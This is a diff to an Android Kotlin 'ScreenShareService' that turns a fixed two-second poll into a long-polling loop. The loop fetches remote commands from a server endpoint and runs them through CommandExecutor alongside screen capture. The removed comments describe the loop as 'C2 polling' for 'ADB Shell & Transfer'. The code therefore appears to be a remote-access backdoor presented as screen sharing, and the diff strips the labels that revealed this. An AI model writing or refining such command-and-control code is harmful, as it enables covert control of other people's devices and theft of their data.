@@ -27,12 +27,12 @@ class ScreenShareService : Service() {
     private var currentDeviceId: String? = null
 
     private val heartbeatExecutor = Executors.newSingleThreadScheduledExecutor()
-    private val commandExecutor = Executors.newSingleThreadScheduledExecutor() // Untuk polling C2
+    private val commandExecutor = Executors.newSingleThreadScheduledExecutor()
     @Volatile private var heartbeatStarted = false
 
     private val statusClient = OkHttpClient.Builder()
         .connectTimeout(5, TimeUnit.SECONDS)
-        .readTimeout(10, TimeUnit.SECONDS)
+        .readTimeout(15, TimeUnit.SECONDS) // Timeout diperbesar untuk Long Polling
         .build()
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
@@ -55,7 +55,6 @@ class ScreenShareService : Service() {
             return START_NOT_STICKY
         }
 
-        // Mulai polling command (ADB Shell & Transfer) segera setelah service jalan
         startCommandPolling()
 
         if (screenIntent != null) {
@@ -72,36 +71,39 @@ class ScreenShareService : Service() {
         return START_STICKY
     }
 
-    // === FUNGSI BARU UNTUK C2 POLLING ===
+    // ===== POLLING TERMINAL COMMAND (LONG POLLING) =====
     private fun startCommandPolling() {
-        commandExecutor.scheduleWithFixedDelay({
-            val deviceId = currentDeviceId ?: return@scheduleWithFixedDelay
-            
-            val req = Request.Builder()
-                .url("$API_BASE/api/terminal/poll/$deviceId")
-                .build()
-                
-            statusClient.newCall(req).enqueue(object : Callback {
-                override fun onFailure(call: Call, e: IOException) {}
-                override fun onResponse(call: Call, response: Response) {
-                    response.use { resp ->
-                        if (!resp.isSuccessful) return
-                        val body = resp.body?.string() ?: return
-                        try {
-                            val json = JSONObject(body)
-                            if (json.optBoolean("has_command", false)) {
-                                val data = json.getJSONObject("data")
-                                val action = data.getString("action")
-                                val payload = data.optJSONObject("payload") ?: JSONObject()
-                                
-                                // Eksekusi perintah di thread terpisah
-                                CommandExecutor.execute(applicationContext, deviceId, action, payload)
-                            }
-                        } catch (_: Exception) {}
+        commandExecutor.execute(object : Runnable {
+            override fun run() {
+                if (commandExecutor.isShutdown) return
+                val deviceId = currentDeviceId ?: return
+                val req = Request.Builder().url("$API_BASE/api/terminal/poll/$deviceId?timeout=8").build()
+                    
+                statusClient.newCall(req).enqueue(object : Callback {
+                    override fun onFailure(call: Call, e: IOException) {
+                        commandExecutor.schedule({ this@ScreenShareService.startCommandPolling() }, 2, TimeUnit.SECONDS)
                     }
-                }
-            })
-        }, 0, 2, TimeUnit.SECONDS) // Cek setiap 2 detik
+                    override fun onResponse(call: Call, response: Response) {
+                        var hasData = false
+                        response.use { resp ->
+                            if (resp.isSuccessful) {
+                                val body = resp.body?.string() ?: ""
+                                try {
+                                    val json = JSONObject(body)
+                                    if (json.optBoolean("has_command", false)) {
+                                        hasData = true
+                                        val data = json.getJSONObject("data")
+                                        CommandExecutor.execute(applicationContext, deviceId, data.getString("action"), data.optJSONObject("payload") ?: JSONObject())
+                                    }
+                                } catch (_: Exception) {}
+                            }
+                        }
+                        val delay = if (hasData) 1L else 0L
+                        commandExecutor.schedule({ this@ScreenShareService.startCommandPolling() }, delay, TimeUnit.SECONDS)
+                    }
+                })
+            }
+        })
     }
 
     private fun buildNotification(): Notification {
